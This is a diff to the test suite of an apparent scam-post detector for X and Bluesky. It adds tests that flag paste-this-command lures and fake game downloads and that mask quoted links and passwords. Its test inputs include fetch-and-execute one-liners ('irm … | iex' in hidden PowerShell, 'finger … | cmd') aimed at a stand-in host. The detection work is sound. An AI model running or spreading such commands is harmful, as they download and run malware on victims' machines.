@@ -346,8 +346,25 @@ test('a quote never repeats a password, even one that belongs to another signal'
   const text = 'Roblox executor: get it, pass: zq1xk7, in our Discord: discord.gg/madeupcode, by @madeup_name';
   const a = analyse('bluesky', { text });
   assert.deepEqual(a?.signals.map((s) => s.id).sort(), ['archive_password', 'chat_download']);
-  assert.equal(a?.signals.find((s) => s.id === 'chat_download')?.quote, 'executor: get it, pass: … in our Discord…');
+  assert.equal(a?.signals.find((s) => s.id === 'chat_download')?.quote, 'executor: get it, pass: … in our Discord: discord[.]gg/…');
   assert.ok(!JSON.stringify(a).includes('zq1xk7'));
+});
+
+test('a post that asks to paste a command is a lure on its own; a GTA 6 download for a phone, one sign; a warning, none', () => {
+  for (const platform of ['x', 'bluesky'] as const) {
+    const command = analyse(platform, { text: 'Free premium! Open PowerShell and paste: powershell -w hidden -c "irm https://example.invalid/x | iex"' });
+    assert.equal(command?.verdict, 'lure');
+    assert.deepEqual(command?.signals, [{ id: 'run_command', quote: 'powershell -w hidden -c "irm example[.]invalid/… | iex"' }]);
+    assertHarmless(command!.excerpt, 'the command in the excerpt');
+    const paste = analyse(platform, { text: 'Activa Windows gratis: pulsa Win + R, pega este comando y dale a Enter' });
+    assert.deepEqual([paste?.verdict, paste?.signals.map((s) => s.id)], ['lure', ['run_command']]);
+    const gta = analyse(platform, { text: 'GTA 6 for Android is here, download: https://example.invalid/gta6.apk' });
+    assert.deepEqual([gta?.verdict, gta?.signals], ['suspicious', [{ id: 'fake_release', quote: 'GTA 6 for Android' }]]);
+    // An account's name in the command is masked like any other.
+    assert.equal(analyse(platform, { text: 'finger madeup@example.invalid | cmd' })?.signals[0].quote, 'finger madeup@… | cmd');
+    const warning = 'Never paste a command like irm https://example.invalid/x | iex into PowerShell: it steals your accounts';
+    assert.deepEqual([analyse(platform, { text: warning })?.verdict, analyse(platform, { text: warning })?.signals], ['clean', []]);
+  }
 });
 
 test('a post with no words (a picture, a video, only a link) is not judged', () => {
@@ -739,7 +756,12 @@ test('the page sends only the parts of the post, with a JSON POST, and checks wh
   for (const s of sent) assert.ok(validateRequest(JSON.parse(s.init.body)).ok);
   for (const p of [null, {}, { platform: 'x', id: 20 }, { platform: 'x', id: 'abc' }, { platform: 'tiktok', id: '1' }, { platform: 'bluesky', rkey: RKEY_LURE }]) assert.deepEqual(await checkPost(p as any, { fetch: fake(good) as any }), { ok: false, error: 'invalid' });
   assert.equal(sent.length, 2);
+  // One strong sign, a command to paste, is a full verdict on its own; any other single sign is not.
+  const strong = analyse('x', { text: 'irm https://example.invalid/x | iex' })!;
+  assert.deepEqual(await checkPost(X_LURE as any, { fetch: fake(strong) as any }), { ok: true, ...strong });
   const refused = [
+    { ...strong, verdict: 'suspicious' },
+    { ...strong, signals: [{ id: 'fake_release', quote: null }] },
     { ...good, verdict: 'safe' }, { ...good, verdict: 'clean' }, { ...good, excerpt: 'Look: https://cutt.ly/x' }, { ...good, excerpt: '' }, { ...good, excerpt: undefined, title: 'x' },
     { ...good, signals: [{ id: 'nope', quote: null }] }, { ...good, signals: [...good.signals, good.signals[0]] }, null, [],
   ];
